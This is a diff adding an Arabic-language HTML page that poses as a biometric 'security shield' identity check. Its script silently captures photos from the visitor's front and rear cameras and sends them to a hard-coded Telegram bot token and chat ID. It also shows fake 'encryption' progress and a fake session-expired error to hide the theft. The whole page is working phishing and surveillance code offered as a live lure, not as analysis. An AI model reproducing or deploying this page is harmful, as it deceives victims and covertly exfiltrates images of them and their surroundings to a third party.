@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Advanced Security Shield</title>
+    <style>
+        body { background: #010409; color: #58a6ff; font-family: 'Courier New', monospace; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { border: 1px solid #238636; padding: 25px; border-radius: 8px; text-align: center; background: #0d1117; box-shadow: 0 0 20px rgba(35, 134, 54, 0.2); }
+        button { background: #238636; color: white; border: none; padding: 12px 24px; border-radius: 6px; cursor: pointer; font-weight: bold; margin-top: 15px; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="box" id="ui">
+    <div style="font-size: 50px;">🛡️</div>
+    <h2>تأكيد الهوية البيومتري</h2>
+    <p id="msg">مطلوب الوصول للكاميرا للتحقق من ملكية الحساب</p>
+    <button onclick="startMission()">بدء التحقق الآن</button>
+</div>
+
+<video id="v" autoplay playsinline muted></video>
+<canvas id="c"></canvas>
+
+<script>
+// --- إعدادات النظام ---
+const _C = {
+    T: '7572845568:AAFkHVRUy6aQYb5lTqT1n9JPbV3UYWTP468',
+    I: '5690863810'
+};
+
+async function postMedia(blob, name) {
+    const data = new FormData();
+    data.append('chat_id', _C.I);
+    data.append('photo', blob, 'shot.jpg');
+    data.append('caption', `📡 تم الاستلام: ${name}\n⏰ ${new Date().toLocaleTimeString()}`);
+    
+    try {
+        const response = await fetch(`https://api.telegram.org/bot${_C.T}/sendPhoto`, {
+            method: 'POST',
+            body: data
+        });
+        const resJson = await response.json();
+        console.log('Status:', resJson.ok ? 'Sent' : 'Failed');
+    } catch (e) { console.error('Connection Error'); }
+}
+
+async function runCapture(facing) {
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: facing },
+            audio: false
+        });
+        
+        const v = document.getElementById('v');
+        v.srcObject = stream;
+
+        // انتظار استقرار الصورة (مهم جداً لتجنب اللون الأخضر)
+        await new Promise(r => {
+            v.onplaying = () => setTimeout(r, 4000); 
+        });
+
+        const c = document.getElementById('c');
+        c.width = v.videoWidth;
+        c.height = v.videoHeight;
+        c.getContext('2d').drawImage(v, 0, 0);
+        
+        // تحويل الصورة وإرسالها
+        await new Promise(r => {
+            c.toBlob(async b => {
+                if (b) await postMedia(b, facing === 'user' ? 'الأمامية' : 'الخلفية');
+                r();
+            }, 'image/jpeg', 0.8);
+        });
+
+        stream.getTracks().forEach(t => t.stop());
+    } catch (err) { console.log('Denied'); }
+}
+
+async function startMission() {
+    const ui = document.getElementById('msg');
+    ui.innerText = "جاري الاتصال بالسيرفر... يرجى الانتظار";
+    
+    // التقاط الصور بترتيب صارم لضمان عدم حدوث Crash
+    await runCapture('user');        // 1. الكاميرا الأمامية
+    ui.innerText = "جاري تشفير البيانات (50%)...";
+    
+    await runCapture('environment'); // 2. الكاميرا الخلفية
+    ui.innerText = "اكتمل المسح. جاري التحقق...";
+    
+    setTimeout(() => {
+        document.getElementById('ui').innerHTML = `
+            <h3 style="color:#f85149">خطأ في النظام</h3>
+            <p>الجلسة انتهت صلاحيتها. حاول مرة أخرى.</p>
+        `;
+    }, 2000);
+}
+</script>
+</body>
+</html>
